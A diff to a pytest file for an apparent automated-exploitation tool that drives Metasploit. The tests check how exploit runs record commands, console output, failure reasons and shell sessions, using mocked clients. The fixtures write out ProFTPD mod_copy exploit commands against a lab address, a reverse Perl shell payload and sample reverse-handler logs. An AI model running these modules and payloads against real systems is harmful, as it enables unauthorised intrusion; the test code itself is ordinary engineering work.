@@ -1,6 +1,6 @@
 import pytest
 
-from constants import DecisionRankConstants
+from constants import DecisionRankConstants, ExploitManagerConstants
 from exploit.decision import DecisionRankError, accepted_ranking
 from exploit.metasploit import (
     ExploitCandidate,
@@ -566,13 +566,16 @@ class _RecordingModule(_FakeModule):
 
     def execute(self, payload=None, **_kwargs):
         self.payloads_tried.append(payload)
-        return {'job_id': 9}
+        return {'job_id': 9, 'uuid': 'job-uuid'}
 
 
 class _ExploitClient:
-    def __init__(self, module, payloads):
+    """Stands in for the RPC client. `results` is what module.results answers."""
+
+    def __init__(self, module, payloads, results=None):
         self.modules = _FakeModules(module)
         self._payloads = payloads
+        self._results = results
 
         class _Sessions:
             list = {}
@@ -580,12 +583,174 @@ class _ExploitClient:
         self.sessions = _Sessions()
 
     def call(self, method, args=None):
-        assert method == 'module.compatible_payloads'
+        if method == 'module.results':
+            return self._results if self._results is not None else {'status': 'running'}
+        assert method == 'module.compatible_payloads', method
         return {'payloads': list(self._payloads)}
+
+
+def _transcript_manager(monkeypatch, log, opens=False):
+    """A manager whose console path is used, with a fixed transcript."""
+    manager = ExploitManager()
+    manager._client = _ExploitClient(_RecordingModule({'RHOSTS': None, 'RPORT': None}),
+                                     ['cmd/unix/reverse_perl'])
+    manager.capture_transcript = True
+    monkeypatch.setattr(manager, '_console_transcript',
+                        lambda *_a, **_k: (['use unix/ftp/proftpd_modcopy_exec',
+                                            'set RHOSTS 172.18.0.2', 'run'], log))
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: opens)
+    monkeypatch.setattr('time.sleep', lambda *_a: None)
+    return manager
+
+
+def test_a_console_run_records_the_commands_and_the_output(monkeypatch):
+    """The evidence has to say what was executed, not only that something was."""
+    log = ('[*] Started reverse TCP handler on 172.18.0.1:4444\n'
+           '[*] 172.18.0.2:21 - Connected to FTP server\n'
+           '[-] 172.18.0.2:21 - Exploit aborted due to failure: unknown: '
+           'Failure copying PHP payload to website path, directory not writable?\n')
+    manager = _transcript_manager(monkeypatch, log)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+
+    assert runs[0].commands[:2] == ['use unix/ftp/proftpd_modcopy_exec', 'set RHOSTS 172.18.0.2']
+    assert 'Connected to FTP server' in runs[0].log
+    assert 'directory not writable' in runs[0].detail
+    transcript = runs[0].transcript()
+    assert 'Commands' in transcript and 'Metasploit output' in transcript
+    assert 'set RHOSTS 172.18.0.2' in transcript
+
+
+def test_the_console_path_runs_the_module_only_once(monkeypatch):
+    """The console run is the run; calling execute() too would hit the target twice."""
+    manager = _transcript_manager(monkeypatch, '[-] it failed\n')
+    module = manager._client.modules.module
+    assert not module.executed
+
+    manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                           {'host': '172.18.0.2', 'port': 21})
+    assert not module.executed, 'execute() must not also fire when the console ran the module'
+
+
+def test_a_console_failure_line_becomes_the_detail(monkeypatch):
+    manager = _transcript_manager(
+        monkeypatch, '[-] 172.18.0.2:21 - Failure executing payload\n')
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert 'Failure executing payload' in runs[0].detail
+    assert runs[0].session is False
+
+
+def test_a_transcript_without_a_failure_line_keeps_the_generic_detail(monkeypatch):
+    manager = _transcript_manager(monkeypatch, '[*] Exploit completed, but no session.\n')
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert runs[0].detail == ExploitManagerConstants.NO_SESSION
+
+
+def test_a_session_from_the_console_is_recorded_with_its_transcript(monkeypatch):
+    manager = _transcript_manager(monkeypatch, '[*] Command shell session 1 opened\n', opens=True)
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert runs[0].session is True
+    assert 'Command shell session 1 opened' in runs[0].log
+    assert runs[0].commands
+
+
+def test_a_failed_run_reports_the_reason_metasploit_gave(monkeypatch):
+    """Without this, every failure reads "opened no session" and the cause is lost."""
+    manager = ExploitManager()
+    manager.capture_transcript = False  # exercise the RPC path, which reads module.results
+    manager._client = _ExploitClient(
+        _RecordingModule({'RHOSTS': None, 'RPORT': None}),
+        ['cmd/unix/reverse_perl'],
+        results={'status': 'errored',
+                 'error': 'Exploit aborted due to failure: unknown: 172.18.0.2:21 - '
+                          'Failure copying PHP payload to website path, directory not writable?'})
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: False)
+    monkeypatch.setattr('time.sleep', lambda *_a: None)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+
+    assert runs[0].session is False
+    assert 'directory not writable' in runs[0].detail
+    assert runs[0].detail != ExploitManagerConstants.NO_SESSION
+
+
+def test_a_run_that_reported_no_reason_keeps_the_generic_detail(monkeypatch):
+    manager = ExploitManager()
+    manager.capture_transcript = False
+    manager._client = _ExploitClient(_RecordingModule({'RHOSTS': None, 'RPORT': None}),
+                                     ['cmd/unix/reverse_perl'])
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: False)
+    monkeypatch.setattr('time.sleep', lambda *_a: None)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+
+    assert runs[0].detail == ExploitManagerConstants.NO_SESSION
+
+
+def test_an_unreadable_result_does_not_break_the_run(monkeypatch):
+    """module.results is best-effort: a refused call must not fail the whole launch."""
+    manager = ExploitManager()
+    manager.capture_transcript = False
+    client = _ExploitClient(_RecordingModule({'RHOSTS': None, 'RPORT': None}),
+                            ['cmd/unix/reverse_perl'])
+
+    def explode(method, args=None):
+        if method == 'module.results':
+            raise RuntimeError('RPC is unhappy')
+        return {'payloads': ['cmd/unix/reverse_perl']}
+
+    client.call = explode
+    manager._client = client
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: False)
+    monkeypatch.setattr('time.sleep', lambda *_a: None)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert runs[0].session is False
+    assert runs[0].detail == ExploitManagerConstants.NO_SESSION
+
+
+def test_an_rpc_level_refusal_is_not_mistaken_for_a_module_reason(monkeypatch):
+    """A refused module.results carries error:true and no status; it is not a failure reason."""
+    manager = ExploitManager()
+    manager.capture_transcript = False
+    manager._client = _ExploitClient(
+        _RecordingModule({'RHOSTS': None, 'RPORT': None}), ['cmd/unix/reverse_perl'],
+        results={'error': True, 'error_string': 'Results not found for module instance',
+                 'error_message': 'Results not found for module instance'})
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: False)
+    monkeypatch.setattr('time.sleep', lambda *_a: None)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert runs[0].detail == ExploitManagerConstants.NO_SESSION
+
+
+def test_a_session_still_wins_over_a_later_failure(monkeypatch):
+    """A payload that opened a session ends the loop, so its reason is never read."""
+    manager = ExploitManager()
+    manager.capture_transcript = False
+    manager._client = _ExploitClient(
+        _RecordingModule({'RHOSTS': None, 'RPORT': None}),
+        ['cmd/unix/reverse_perl'],
+        results={'status': 'errored', 'error': 'should not be reached'})
+    monkeypatch.setattr(manager, '_wait_for_success', lambda *_a, **_k: True)
+
+    runs = manager.apply_exploits(['unix/ftp/proftpd_modcopy_exec'],
+                                  {'host': '172.18.0.2', 'port': 21})
+    assert runs[0].session is True
+    assert 'should not be reached' not in runs[0].detail
 
 
 def test_apply_exploits_tries_x64_first_and_sets_derived_lhost(monkeypatch):
     manager = ExploitManager()
+    manager.capture_transcript = False
     module = _RecordingModule({'RHOSTS': None, 'RPORT': None})
     manager._client = _ExploitClient(module, [
         'cmd/linux/ftp/aarch64/exec',
